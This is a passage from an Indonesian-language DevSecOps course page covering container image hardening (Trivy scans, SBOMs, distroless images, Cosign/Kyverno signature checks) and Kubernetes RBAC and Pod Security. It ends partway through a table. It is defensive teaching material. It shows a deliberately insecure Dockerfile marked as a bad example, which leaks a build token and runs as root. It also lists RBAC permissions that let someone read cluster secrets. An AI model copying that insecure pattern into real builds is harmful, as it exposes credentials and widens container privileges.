+    <p>Sebelum image diizinkan masuk ke registry produksi, pipeline wajib memindai lapisan image menggunakan <strong>Trivy 0.77.0</strong> — satu binary serbaguna untuk memindai kerentanan OS &amp; dependensi aplikasi (<code>vuln</code>), salah konfigurasi (<code>misconfig</code>), kebocoran secret tak sengaja (<code>secret</code>), serta menerbitkan <strong>SBOM (Software Bill of Materials)</strong> berformat standar <strong>CycloneDX</strong> atau <strong>SPDX</strong>. Agar tim tidak tenggelam dalam <em>alert fatigue</em> akibat CVE tanpa patch atau modul yang tak terpakai, kombinasikan <code>--ignore-unfixed</code> dengan file penapisan terdokumentasi <code>.trivyignore.yaml</code> atau dokumen <strong>VEX (Vulnerability Exploitability eXchange)</strong>.</p>
+    <p>Namun image bersih pun sia-sia jika seseorang dapat menukar isi tag <code>:2.1</code> atau <code>:latest</code> di registry (<em>tag tampering</em>). Oleh sebab itu, terapkan <strong>immutable SHA256 digest pinning</strong> saat deployment dan tandatangani image secara kriptografis menggunakan <strong>Cosign (Sigstore)</strong> dalam mode <em>keyless OIDC</em> — sehingga Kubernetes menolak menjalankan image apa pun yang tidak berasal dari workflow CI resmi organisasi!</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr>
+        <th>Base Image</th>
+        <th>Ukuran Rata-Rata</th>
+        <th>Shell &amp; Pkg Mgr?</th>
+        <th>Permukaan CVE</th>
+        <th>Rekomendasi Penggunaan</th>
+      </tr>
+    </thead>
+    <tbody>
+      <tr><td><code>ubuntu:24.04</code> / <code>debian:12</code></td><td>~80–130 MB</td><td>Ya (<code>bash</code>, <code>apt</code>)</td><td>Tinggi (puluhan paket)</td><td>Hanya untuk <em>build stage</em> atau debugging lokal terisolasi.</td></tr>
+      <tr><td><code>alpine:3.21</code></td><td>~8 MB</td><td>Ya (<code>sh</code>, <code>apk</code>)</td><td>Rendah (musl libc)</td><td>Cocok bila perlu shell minimal; hati-hati kompatibilitas <code>glibc</code>.</td></tr>
+      <tr><td><strong><code>distroless/static:nonroot</code></strong></td><td>~2–20 MB</td><td><strong>Tidak ada!</strong></td><td>Sangat rendah</td><td>Pilihan utama Go, Rust, Java, &amp; Node.js di produksi.</td></tr>
+      <tr><td><strong><code>cgr.dev/chainguard/*</code> (Wolfi)</strong></td><td>~4–18 MB</td><td>Tidak (varian runtime)</td><td>Mendekati 0 CVE</td><td>Produksi enterprise butuh rebuild harian + glibc kompatibel.</td></tr>
+      <tr><td><code>scratch</code></td><td>0 MB (+ binary)</td><td><strong>Tidak ada!</strong></td><td>Minimal mutlak</td><td>Binary Go/Rust terkompilasi statis (sertakan <code>ca-certificates</code> &amp; <code>tzdata</code>).</td></tr>
+    </tbody>
+  </table>
+
+  <div class="cmp">
+    <div class="cmpc bad">
+      <div class="cmph">✕ BURUK — Single-Stage Root, Tag :latest &amp; Layer Bocor</div>
+      <div class="cmpb"><pre>FROM node:20              # ~1.1 GB, penuh tool &amp; CVE!
+WORKDIR /app
+ARG NPM_TOKEN             # TERLIHAT di docker history!
+COPY . .                  # .git &amp; .env ikut tercopy!
+RUN npm install           # tanpa lockfile ketat
+RUN apt-get install -y curl vim
+CMD ["node", "server.js"] # berjalan sebagai UID 0 (root)!</pre></div>
+    </div>
+    <div class="cmpc good">
+      <div class="cmph">✓ BAIK — Multi-Stage Distroless Non-Root + Secret Mount</div>
+      <div class="cmpb"><pre># Build stage (di-pin SHA256 digest!)
+FROM node:22-slim@sha256:0000examplebuilddigest AS builder
+WORKDIR /src
+COPY package.json package-lock.json ./
+RUN --mount=type=secret,id=npmrc,target=/root/.npmrc \
+    npm ci --omit=dev --ignore-scripts
+COPY src/ ./src/
+
+# Runtime stage: tanpa shell, tanpa npm, non-root UID 65532!
+FROM gcr.io/distroless/nodejs22-debian12:nonroot@sha256:0000examplerun
+WORKDIR /app
+COPY --from=builder --chown=65532:65532 /src /app
+USER 65532:65532
+ENTRYPOINT ["/nodejs/bin/node", "src/server.js"]</pre></div>
+    </div>
+  </div>
+
+  <!-- SVG Diagram: Cosign / Sigstore Keyless OIDC Signing + Rekor + Kyverno Verify -->
+  <div class="viz-wrap">
+    <div class="viz-title">Rantai Kepercayaan Sigstore / Cosign Keyless Signing &amp; Verifikasi Admission K8s</div>
+    <div class="viz-body">
+      <div class="cs-svg-scroll cs-svg-wide">
+        <svg viewBox="0 0 880 212" role="img" aria-label="Diagram alur Sigstore Cosign keyless signing dengan GitHub OIDC, Fulcio CA, Rekor Transparency Log, dan verifikasi Kyverno di Kubernetes">
+          <defs>
+            <marker id="pc2_sig_arr" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+              <path d="M 0 1.5 L 8.5 5 L 0 8.5 z" fill="#5eead4"/>
+            </marker>
+            <marker id="pc2_sig_arr_g" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+              <path d="M 0 1.5 L 8.5 5 L 0 8.5 z" fill="#4ade80"/>
+            </marker>
+          </defs>
+          <rect x="6" y="6" width="868" height="200" rx="12" fill="#0b0d13" stroke="rgba(255,255,255,0.09)"/>
+          <text x="24" y="29" font-family="IBM Plex Mono, monospace" font-size="11" font-weight="600" fill="#5eead4">SIGSTORE KEYLESS SIGNING: TANPA PRIVATE KEY STATIS DI CI/CD SECRETS!</text>
+
+          <rect x="20" y="54" width="144" height="90" rx="8" fill="#172554" stroke="#60a5fa"/>
+          <text x="92" y="80" font-family="DM Sans, sans-serif" font-size="11" font-weight="700" fill="#e0f2fe" text-anchor="middle">1. CI/CD Runner</text>
+          <text x="92" y="98" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#93c5fd" text-anchor="middle">GitHub OIDC JWT</text>
+          <text x="92" y="114" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#cbd5e1" text-anchor="middle">repo + ref:main</text>
+          <text x="92" y="130" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#86efac" text-anchor="middle">ephemeral keypair</text>
+
+          <rect x="192" y="54" width="142" height="90" rx="8" fill="#312e81" stroke="#a78bfa"/>
+          <text x="263" y="80" font-family="DM Sans, sans-serif" font-size="11" font-weight="700" fill="#ede9fe" text-anchor="middle">2. Fulcio CA</text>
+          <text x="263" y="98" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#c4b5fd" text-anchor="middle">Cek OIDC Token</text>
+          <text x="263" y="114" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#cbd5e1" text-anchor="middle">Cert X.509 ~10 mnt</text>
+          <text x="263" y="130" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#fde68a" text-anchor="middle">No key disimpan!</text>
+
+          <rect x="362" y="54" width="150" height="90" rx="8" fill="#134e4a" stroke="#2dd4bf"/>
+          <text x="437" y="80" font-family="DM Sans, sans-serif" font-size="11" font-weight="700" fill="#ccfbf1" text-anchor="middle">3. OCI Registry</text>
+          <text x="437" y="98" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#5eead4" text-anchor="middle">image@sha256:...</text>
+          <text x="437" y="114" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#cbd5e1" text-anchor="middle">.sig + SBOM .att</text>
+          <text x="437" y="130" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#86efac" text-anchor="middle">Digest Immutable</text>
+
+          <rect x="540" y="54" width="144" height="90" rx="8" fill="#3f2b12" stroke="#f59e0b"/>
+          <text x="612" y="80" font-family="DM Sans, sans-serif" font-size="11" font-weight="700" fill="#fef3c7" text-anchor="middle">4. Rekor Log</text>
+          <text x="612" y="98" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#fde68a" text-anchor="middle">Append-Only Merkle</text>
+          <text x="612" y="114" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#cbd5e1" text-anchor="middle">Bukti Timestamp</text>
+          <text x="612" y="130" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#fca5a5" text-anchor="middle">Anti-Backdate</text>
+
+          <rect x="712" y="54" width="148" height="90" rx="8" fill="#14532d" stroke="#4ade80"/>
+          <text x="786" y="80" font-family="DM Sans, sans-serif" font-size="11" font-weight="700" fill="#dcfce7" text-anchor="middle">5. Kyverno / K8s</text>
+          <text x="786" y="98" font-family="IBM Plex Mono, monospace" font-size="8.6" fill="#86efac" text-anchor="middle">verifyImages</text>
+          <text x="786" y="114" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#cbd5e1" text-anchor="middle">Cek issuer+subject</text>
+          <text x="786" y="130" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#4ade80" text-anchor="middle">Allow / Reject Pod</text>
+
+          <line x1="164" y1="99" x2="189" y2="99" stroke="#5eead4" stroke-width="1.7" marker-end="url(#pc2_sig_arr)"/>
+          <line x1="334" y1="99" x2="359" y2="99" stroke="#5eead4" stroke-width="1.7" marker-end="url(#pc2_sig_arr)"/>
+          <line x1="512" y1="99" x2="537" y2="99" stroke="#5eead4" stroke-width="1.7" marker-end="url(#pc2_sig_arr)"/>
+          <line x1="684" y1="99" x2="709" y2="99" stroke="#4ade80" stroke-width="1.8" marker-end="url(#pc2_sig_arr_g)"/>
+
+          <rect x="20" y="160" width="840" height="32" rx="6" fill="#131620" stroke="#475569"/>
+          <text x="440" y="180" font-family="IBM Plex Mono, monospace" font-size="9.5" fill="#cbd5e1" text-anchor="middle">Jika penyerang menukar image dengan tag :2.1 di registry, digest SHA256 tidak cocok tanda tangan -&gt; Kyverno MENOLAK deploy!</text>
+        </svg>
+      </div>
+    </div>
+  </div>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">BASH / YAML</span><span class="cf">trivy-0.77-and-cosign.sh</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Trivy 0.77.0 — scan CVE, secret bocor, &amp; salah konfigurasi sekaligus (fail gate CI!)</span>
+<span class="fn">trivy</span> --version   <span class="cm"># Version: 0.77.0</span>
+<span class="fn">trivy</span> image \
+  --scanners vuln,secret,misconfig \
+  --severity CRITICAL,HIGH --ignore-unfixed --exit-code <span class="nm">1</span> \
+  ghcr.io/example-corp/webapp@sha256:0000exampledigest
+
+<span class="cm"># 2. Terbitkan SBOM CycloneDX + saring false-positive terdokumentasi lewat VEX / .trivyignore.yaml</span>
+<span class="fn">trivy</span> image --format cyclonedx -o sbom.cdx.json ghcr.io/example-corp/webapp@sha256:0000exampledigest
+<span class="fn">trivy</span> image --vex vex-policy.openvex.json --ignorefile .trivyignore.yaml ghcr.io/example-corp/webapp@sha256:0000exampledigest
+
+<span class="cm"># 3. Cosign keyless signing + attach SBOM attestation (di GitHub Actions dengan id-token: write)</span>
+<span class="fn">cosign</span> sign --yes ghcr.io/example-corp/webapp@sha256:0000exampledigest
+<span class="fn">cosign</span> attest --yes --type cyclonedx --predicate sbom.cdx.json ghcr.io/example-corp/webapp@sha256:0000exampledigest
+
+<span class="cm"># 4. Verifikasi signature &amp; identitas repo resmi sebelum masuk cluster produksi</span>
+<span class="fn">cosign</span> verify ghcr.io/example-corp/webapp@sha256:0000exampledigest \
+  --certificate-oidc-issuer https://token.actions.githubusercontent.com \
+  --certificate-identity-regexp <span class="st">"^https://github.com/example-corp/.+@refs/heads/main$"</span></pre></div>
+  </div>
+
+  <div class="callout warn">
+    <div class="cico">⚠️</div>
+    <div class="ctxt">
+      <strong>3 Jebakan Dockerfile &amp; Registry yang Kerap Terlewat</strong>
+      1) <strong><code>ARG SECRET=...</code> atau <code>ENV</code> di Dockerfile:</strong> Nilai build-arg tersimpan di metadata layer dan dapat dibaca dengan <code>docker history</code>; selalu gunakan BuildKit <code>RUN --mount=type=secret</code>!<br>
+      2) <strong>Tanpa <code>.dockerignore</code>:</strong> File <code>.git/</code>, <code>.env</code>, dan kunci SSH lokal ikut terbungkus permanen ke image walaupun dihapus di instruksi <code>RUN rm</code> layer berikutnya.<br>
+      3) <strong>Debugging Distroless?</strong> Jangan masukkan <code>curl/bash</code> ke image produksi! Gunakan <strong>Kubernetes Ephemeral Containers</strong> (<code>kubectl debug -it pod --image=busybox:1.36 --target=app</code>) saat troubleshooting terotorisasi.
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>Matriks Triage CVE, VEX &amp; Penegakan Kyverno <code>verifyImages</code></h4>
+    <p>Memblokir build secara buta setiap kali muncul CVE <em>LOW</em> tanpa patch hanya akan mendorong developer mencari jalan pintas. Gunakan matriks triage berbasis eksposur nyata, catat pengecualian bertanggal kedaluwarsa di <code>.trivyignore.yaml</code>, dan pastikan cluster produksi hanya menjalankan image yang lulus verifikasi <strong>Cosign + attestasi SBOM</strong> melalui Kyverno:</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr><th>Temuan Trivy 0.77.0</th><th>Kondisi Eksploitabilitas</th><th>Tindakan Pipeline / SLA</th></tr>
+    </thead>
+    <tbody>
+      <tr><td>Secret / Private Key (<code>--scanners secret</code>)</td><td>Token aktif di layer image mana pun.</td><td><span class="cs-badge-red">BLOCK PR</span> + rotasi kunci segera (SLA &lt; 1 jam).</td></tr>
+      <tr><td>CVE <code>CRITICAL</code> (Fix Tersedia)</td><td>Reachable pada dependency runtime produksi.</td><td><span class="cs-badge-red">BLOCK DEPLOY</span>; rebuild &amp; patch (SLA 24–72 jam).</td></tr>
+      <tr><td>CVE <code>CRITICAL/HIGH</code> (Unfixed)</td><td>Tidak ada patch resmi; fungsi tidak dipakai.</td><td>Verifikasi mitigasi WAF/seccomp, catat <strong>VEX</strong> (<code>not_affected</code>) &amp; tinjau 14 hari.</td></tr>
+      <tr><td>CVE pada Paket OS yang Tak Terpakai</td><td>Berada di base image besar (<code>ubuntu</code>/<code>debian</code>).</td><td>Jangan ditambal satu-satu — migrasi ke <strong>Distroless / Chainguard</strong>!</td></tr>
+    </tbody>
+  </table>
+
+  <div class="cb">
+    <div class="cbh"><div class="cbd"><span class="d1"></span><span class="d2"></span><span class="d3"></span></div><span class="cl">YAML</span><span class="cf">kyverno-verify-cosign-and-trivyignore.yaml</span></div>
+    <div class="cbb"><pre><span class="cm"># 1. Kyverno ClusterPolicy: tolak pod produksi jika image tidak ditandatangani CI resmi!</span>
+<span class="kw">apiVersion</span>: kyverno.io/v1
+<span class="kw">kind</span>: ClusterPolicy
+<span class="kw">metadata</span>:
+  <span class="kw">name</span>: verify-signed-prod-images
+<span class="kw">spec</span>:
+  <span class="kw">validationFailureAction</span>: Enforce
+  <span class="kw">webhookTimeoutSeconds</span>: <span class="nm">15</span>
+  <span class="kw">rules</span>:
+    - <span class="kw">name</span>: verify-cosign-keyless-and-sbom
+      <span class="kw">match</span>: { <span class="kw">any</span>: [{ <span class="kw">resources</span>: { <span class="kw">kinds</span>: [<span class="st">"Pod"</span>], <span class="kw">namespaces</span>: [<span class="st">"prod"</span>] } }] }
+      <span class="kw">verifyImages</span>:
+        - <span class="kw">imageReferences</span>: [<span class="st">"ghcr.io/example-corp/*"</span>]
+          <span class="kw">mutateDigest</span>: <span class="nm">true</span>
+          <span class="kw">attestors</span>:
+            - <span class="kw">entries</span>:
+                - <span class="kw">keyless</span>:
+                    <span class="kw">issuer</span>: <span class="st">"https://token.actions.githubusercontent.com"</span>
+                    <span class="kw">subjectRegExp</span>: <span class="st">"^https://github.com/example-corp/.+@refs/heads/main$"</span>
+                    <span class="kw">rekor</span>: { <span class="kw">url</span>: <span class="st">"https://rekor.sigstore.dev"</span> }
+
+<span class="cm"># 2. Contoh .trivyignore.yaml (selalu beri alasan + tanggal kedaluwarsa!)</span>
+<span class="kw">vulnerabilities</span>:
+  - <span class="kw">id</span>: CVE-2024-00001
+    <span class="kw">statement</span>: <span class="st">"Fungsi parser XML tidak pernah dipanggil di service ini"</span>
+    <span class="kw">expired_at</span>: <span class="st">"2027-01-31"</span></pre></div>
+  </div>
+
+  <div class="cc">
+    <h3>Ringkasan &amp; Latihan — 2.2 Image Hardening, Trivy 0.77.0 &amp; Cosign</h3>
+    <ul>
+      <li>Gunakan <strong>multi-stage build</strong> + base image <strong>Distroless / Chainguard / Scratch</strong> dengan user non-root (<code>UID 65532</code> atau <code>10001</code>) dan <code>.dockerignore</code> ketat.</li>
+      <li>Jadikan <strong>Trivy 0.77.0</strong> gerbang CI otomatis untuk memindai <code>vuln,secret,misconfig</code>, menerbitkan <strong>SBOM CycloneDX</strong>, dan mengelola pengecualian secara transparan memakai <strong>VEX</strong>.</li>
+      <li>Selalu deploy memakai <strong>immutable <code>@sha256:</code> digest</strong> dan tegakkan verifikasi <strong>Cosign / Sigstore</strong> di sisi admission controller cluster.</li>
+      <li><strong>Latihan Mandiri:</strong> Bandingkan output <code>trivy image --severity CRITICAL,HIGH</code> pada image <code>node:20</code> vs <code>gcr.io/distroless/nodejs22-debian12:nonroot</code> di lab lokal, lalu buat SBOM CycloneDX-nya.</li>
+    </ul>
+  </div>
+</div><!-- /pc2b -->
+
+<!-- ═══════════════════════════════════════════════════════════════════════════
+     2.3 KUBERNETES RBAC, POD SECURITY STANDARDS (RESTRICTED) & OPA/KYVERNO
+     ═══════════════════════════════════════════════════════════════════════════ -->
+<div class="sub" id="pc2c">
+  <div class="subtit"><span class="ac">2.3</span> Kubernetes RBAC, Pod Security Standards (Restricted) &amp; OPA/Kyverno <span class="subid">// admission pipeline · least privilege · policy-as-code</span></div>
+
+  <div class="prose">
+    <p>Setiap operasi <code>kubectl</code> maupun panggilan API dari pod melintasi gerbang tunggal bernama <strong>kube-apiserver</strong>. Sebelum manifest Pod tersimpan di database <strong>etcd</strong> (yang wajib dienkripsi <em>at-rest</em> via <code>EncryptionConfiguration</code> + KMS!), permintaan harus lolos tiga fase berurutan: <strong>Authentication</strong> (sertifikat X.509, OIDC, atau projected ServiceAccount token berumur pendek), <strong>Authorization</strong> (evaluasi aturan RBAC <em>deny-by-default</em>), serta <strong>Admission Control</strong> (<code>Pod Security Admission</code>, webhook <strong>Kyverno</strong>, <strong>OPA Gatekeeper</strong>, atau fitur native CEL <code>ValidatingAdmissionPolicy</code>).</p>
+    <p>Kesalahan konfigurasi Kubernetes paling berdampak besar meliputi pemberian <code>cluster-admin</code> ke <code>ServiceAccount</code> aplikasi, membiarkan <code>automountServiceAccountToken: true</code> secara default (memudahkan penyerang RCE mencuri token API dari dalam pod), menganggap Kubernetes <code>Secret</code> aman padahal hanya di-encode <strong>Base64</strong> (bukan dienkripsi!), serta tidak mengaktifkan label namespace <code>pod-security.kubernetes.io/enforce=restricted</code> sehingga pod <code>privileged: true</code> bebas dijadwalkan.</p>
+  </div>
+
+  <!-- SVG Diagram: Kubernetes API Server AuthN -> AuthZ -> Admission -> etcd -->
+  <div class="viz-wrap">
+    <div class="viz-title">Pipeline Keamanan kube-apiserver: AuthN → RBAC AuthZ → Admission (PSS / Kyverno / OPA) → etcd</div>
+    <div class="viz-body">
+      <div class="cs-svg-scroll cs-svg-wide">
+        <svg viewBox="0 0 880 176" role="img" aria-label="Diagram alur request Kubernetes API Server melalui Authentication, Authorization RBAC, Mutating dan Validating Admission Control menuju etcd terenkripsi">
+          <defs>
+            <marker id="pc2_api_arr" viewBox="0 0 10 10" refX="8" refY="5" markerWidth="6" markerHeight="6" orient="auto">
+              <path d="M 0 1.5 L 8.5 5 L 0 8.5 z" fill="#60a5fa"/>
+            </marker>
+          </defs>
+          <rect x="6" y="6" width="868" height="164" rx="12" fill="#0b0d13" stroke="rgba(255,255,255,0.09)"/>
+          <text x="24" y="29" font-family="IBM Plex Mono, monospace" font-size="11" font-weight="600" fill="#5eead4">KUBERNETES API REQUEST LIFECYCLE — K8S AUDIT LOG MEREKAM SETIAP KEPUTUSAN</text>
+
+          <rect x="20" y="54" width="106" height="80" rx="8" fill="#1e293b" stroke="#64748b"/>
+          <text x="73" y="88" font-family="DM Sans, sans-serif" font-size="11" font-weight="700" fill="#f1f5f9" text-anchor="middle">Client / Pod</text>
+          <text x="73" y="106" font-family="IBM Plex Mono, monospace" font-size="8.4" fill="#93c5fd" text-anchor="middle">kubectl · CI/CD</text>
+          <text x="73" y="121" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#cbd5e1" text-anchor="middle">HTTPS :6443</text>
+
+          <rect x="148" y="54" width="122" height="80" rx="8" fill="#172554" stroke="#60a5fa"/>
+          <text x="209" y="82" font-family="IBM Plex Mono, monospace" font-size="9.5" font-weight="700" fill="#93c5fd" text-anchor="middle">1. AuthN</text>
+          <text x="209" y="100" font-family="DM Sans, sans-serif" font-size="10.2" fill="#e0f2fe" text-anchor="middle">OIDC / X.509</text>
+          <text x="209" y="116" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#cbd5e1" text-anchor="middle">Projected SA JWT</text>
+
+          <rect x="292" y="54" width="124" height="80" rx="8" fill="#312e81" stroke="#a78bfa"/>
+          <text x="354" y="82" font-family="IBM Plex Mono, monospace" font-size="9.5" font-weight="700" fill="#c4b5fd" text-anchor="middle">2. AuthZ (RBAC)</text>
+          <text x="354" y="100" font-family="DM Sans, sans-serif" font-size="10.2" fill="#ede9fe" text-anchor="middle">Role / Binding</text>
+          <text x="354" y="116" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#fde68a" text-anchor="middle">Deny by default</text>
+
+          <rect x="438" y="54" width="130" height="80" rx="8" fill="#134e4a" stroke="#2dd4bf"/>
+          <text x="503" y="82" font-family="IBM Plex Mono, monospace" font-size="9.5" font-weight="700" fill="#5eead4" text-anchor="middle">3. Mutating</text>
+          <text x="503" y="100" font-family="DM Sans, sans-serif" font-size="10.2" fill="#ccfbf1" text-anchor="middle">Admission Hook</text>
+          <text x="503" y="116" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#cbd5e1" text-anchor="middle">Sidecar / Default</text>
+
+          <rect x="590" y="54" width="144" height="80" rx="8" fill="#3f2b12" stroke="#f59e0b"/>
+          <text x="662" y="82" font-family="IBM Plex Mono, monospace" font-size="9.5" font-weight="700" fill="#fde68a" text-anchor="middle">4. Validating</text>
+          <text x="662" y="100" font-family="DM Sans, sans-serif" font-size="10.2" fill="#fef3c7" text-anchor="middle">PSA · Kyverno</text>
+          <text x="662" y="116" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#fca5a5" text-anchor="middle">OPA · CEL Policy</text>
+
+          <rect x="756" y="54" width="104" height="80" rx="8" fill="#14532d" stroke="#4ade80"/>
+          <text x="808" y="82" font-family="IBM Plex Mono, monospace" font-size="9.5" font-weight="700" fill="#86efac" text-anchor="middle">5. etcd</text>
+          <text x="808" y="100" font-family="DM Sans, sans-serif" font-size="10.2" fill="#dcfce7" text-anchor="middle">At-Rest KMS</text>
+          <text x="808" y="116" font-family="IBM Plex Mono, monospace" font-size="8.2" fill="#bbf7d0" text-anchor="middle">AES-GCM DEK</text>
+
+          <line x1="126" y1="94" x2="145" y2="94" stroke="#60a5fa" stroke-width="1.6" marker-end="url(#pc2_api_arr)"/>
+          <line x1="270" y1="94" x2="289" y2="94" stroke="#60a5fa" stroke-width="1.6" marker-end="url(#pc2_api_arr)"/>
+          <line x1="416" y1="94" x2="435" y2="94" stroke="#60a5fa" stroke-width="1.6" marker-end="url(#pc2_api_arr)"/>
+          <line x1="568" y1="94" x2="587" y2="94" stroke="#60a5fa" stroke-width="1.6" marker-end="url(#pc2_api_arr)"/>
+          <line x1="734" y1="94" x2="753" y2="94" stroke="#60a5fa" stroke-width="1.6" marker-end="url(#pc2_api_arr)"/>
+          <text x="440" y="155" font-family="IBM Plex Mono, monospace" font-size="9.2" fill="#94a3b8" text-anchor="middle">Jika 1 Validating Admission menolak (mis. privileged: true atau unsigned image), objek TIDAK pernah ditulis ke etcd!</text>
+        </svg>
+      </div>
+    </div>
+  </div>
+
+  <!-- INTERACTIVE VIZ 2: UPGRADED K8s Pod Hardening Calculator + Live YAML + RBAC + Kyverno + OPA Rego -->
+  <div class="viz-wrap">
+    <div class="viz-title">Interactive K8s Pod Hardening Calculator + Live YAML, RBAC, Kyverno &amp; OPA Rego</div>
+    <div class="viz-body">
+      <div class="cs-ctrl-row">
+        <button type="button" class="cs-pill-btn" id="pc2_k8s_preset_vuln">Preset: Rentan (100)</button>
+        <button type="button" class="cs-pill-btn" id="pc2_k8s_preset_base">Preset: Baseline Parsial</button>
+        <button type="button" class="cs-pill-btn" id="pc2_k8s_preset_hard">Preset: PSS Restricted (0)</button>
+      </div>
+
+      <div class="pc2-score-box">
+        <div class="pc2-score-head">
+          <div>
+            <div style="font-family:'IBM Plex Mono',monospace;font-size:10px;color:#94a3b8;text-transform:uppercase;letter-spacing:.05em;margin-bottom:4px;">Skor Risiko Pod / Namespace</div>
+            <div style="display:flex;align-items:baseline;gap:10px;flex-wrap:wrap;">
+              <span class="pc2-score-num" id="pc2_k8s_score" style="color:#fca5a5;">100</span>
+              <span style="font-family:'IBM Plex Mono',monospace;font-size:12px;color:#94a3b8;">/ 100</span>
+              <span id="pc2_k8s_risk_badge" class="cs-badge-red">CRITICAL</span>
+              <span id="pc2_k8s_pss_badge" class="cs-badge-purple">PSS: PRIVILEGED</span>
+            </div>
+          </div>
+          <div id="pc2_k8s_summary" style="font-size:12px;color:#cbd5e1;max-width:410px;line-height:1.52;"></div>
+        </div>
+        <div class="cs-meter-track">
+          <div class="cs-meter-fill" id="pc2_k8s_meter" style="width:100%;background:#f87171;"></div>
+        </div>
+      </div>
+
+      <div class="cs-split-2" style="margin-bottom:14px;" id="pc2_k8s_controls">
+        <label class="pc2-ctrl-card">
+          <input type="checkbox" id="pc2_c_nonroot">
+          <div>
+            <div class="pc2-ctrl-name">runAsNonRoot: true (UID/GID 10001)</div>
+            <div class="pc2-ctrl-desc">Wajib PSS Restricted — tolak container berjalan sebagai root (UID 0).</div>
+          </div>
+          <span class="pc2-ctrl-pts">-14</span>
+        </label>
+        <label class="pc2-ctrl-card">
+          <input type="checkbox" id="pc2_c_rofs">
+          <div>
+            <div class="pc2-ctrl-name">readOnlyRootFilesystem: true</div>
+            <div class="pc2-ctrl-desc">Cegah drop binary backdoor ke root FS; pasang <code>/tmp</code> emptyDir terbatas.</div>
+          </div>
+          <span class="pc2-ctrl-pts">-12</span>
+        </label>
+        <label class="pc2-ctrl-card">
+          <input type="checkbox" id="pc2_c_dropall">
+          <div>
+            <div class="pc2-ctrl-name">capabilities.drop: ["ALL"]</div>
+            <div class="pc2-ctrl-desc">Wajib PSS Restricted — cabut seluruh Linux capabilities berbahaya.</div>
+          </div>
+          <span class="pc2-ctrl-pts">-16</span>
+        </label>
+        <label class="pc2-ctrl-card">
+          <input type="checkbox" id="pc2_c_nope">
+          <div>
+            <div class="pc2-ctrl-name">allowPrivilegeEscalation: false</div>
+            <div class="pc2-ctrl-desc">Wajib PSS Restricted — blokir eskalasi via bit <code>setuid/setgid</code>.</div>
+          </div>
+          <span class="pc2-ctrl-pts">-14</span>
+        </label>
+        <label class="pc2-ctrl-card">
+          <input type="checkbox" id="pc2_c_seccomp">
+          <div>
+            <div class="pc2-ctrl-name">seccompProfile: RuntimeDefault</div>
+            <div class="pc2-ctrl-desc">Wajib PSS Restricted — blokir ~44+ syscall berisiko tinggi di kernel.</div>
+          </div>
+          <span class="pc2-ctrl-pts">-10</span>
+        </label>
+        <label class="pc2-ctrl-card">
+          <input type="checkbox" id="pc2_c_nohost">
+          <div>
+            <div class="pc2-ctrl-name">No docker.sock / privileged / hostNS</div>
+            <div class="pc2-ctrl-desc">Matikan <code>privileged</code>, <code>hostPID</code>, <code>hostNetwork</code>, &amp; hostPath sensitif.</div>
+          </div>
+          <span class="pc2-ctrl-pts">-18</span>
+        </label>
+        <label class="pc2-ctrl-card">
+          <input type="checkbox" id="pc2_c_rbac">
+          <div>
+            <div class="pc2-ctrl-name">automountSAToken: false + Scoped Role</div>
+            <div class="pc2-ctrl-desc">Jangan mount token API otomatis; cabut <code>cluster-admin</code> ke Role minimal.</div>
+          </div>
+          <span class="pc2-ctrl-pts">-10</span>
+        </label>
+        <label class="pc2-ctrl-card">
+          <input type="checkbox" id="pc2_c_digest">
+          <div>
+            <div class="pc2-ctrl-name">Digest @sha256 + Limits + NetPolicy</div>
+            <div class="pc2-ctrl-desc">Anti tag tampering, cegah OOM/CPU DoS, dan batasi lateral movement.</div>
+          </div>
+          <span class="pc2-ctrl-pts">-6</span>
+        </label>
+      </div>
+
+      <div style="display:flex;align-items:center;justify-content:space-between;gap:10px;flex-wrap:wrap;margin-bottom:8px;">
+        <div class="cs-ctrl-row" style="margin-bottom:0;" id="pc2_k8s_tabs">
+          <button type="button" class="cs-pill-btn active" data-tab="pod">1. Pod YAML</button>
+          <button type="button" class="cs-pill-btn" data-tab="rbac">2. RBAC Role</button>
+          <button type="button" class="cs-pill-btn" data-tab="kyverno">3. Kyverno Policy</button>
+          <button type="button" class="cs-pill-btn" data-tab="rego">4. OPA / Rego</button>
+        </div>
+        <button type="button" class="pc2-copy-btn" id="pc2_k8s_copy">Salin Output</button>
+      </div>
+      <div class="cs-console" id="pc2_k8s_out"></div>
+    </div>
+  </div>
+
+  <div class="prose">
+    <h4>Vektor Eskalasi RBAC Kubernetes yang Sering Luput dari Audit</h4>
+    <p>Banyak auditor hanya mencari binding <code>cluster-admin</code>, padahal ada izin spesifik yang diam-diam memberikan kendali setara penuh di cluster:</p>
+  </div>
+
+  <table class="rt">
+    <thead>
+      <tr>
+        <th>Izin RBAC Berisiko</th>
+        <th>Dampak Eskalasi (Red Team)</th>
+        <th>Hardening / Alternatif Aman</th>
+      </tr>
+    </thead>
+    <tbody>
+      <tr><td><code>secrets</code> (<code>get</code>, <code>list</code>, <code>watch</code>)</td><td>Membaca seluruh token ServiceAccount &amp; DB password di namespace/cluster.</td><td>Batasi via <code>resourceNames</code> atau gunakan <strong>External Secrets Operator / Vault</strong>.</td></tr>
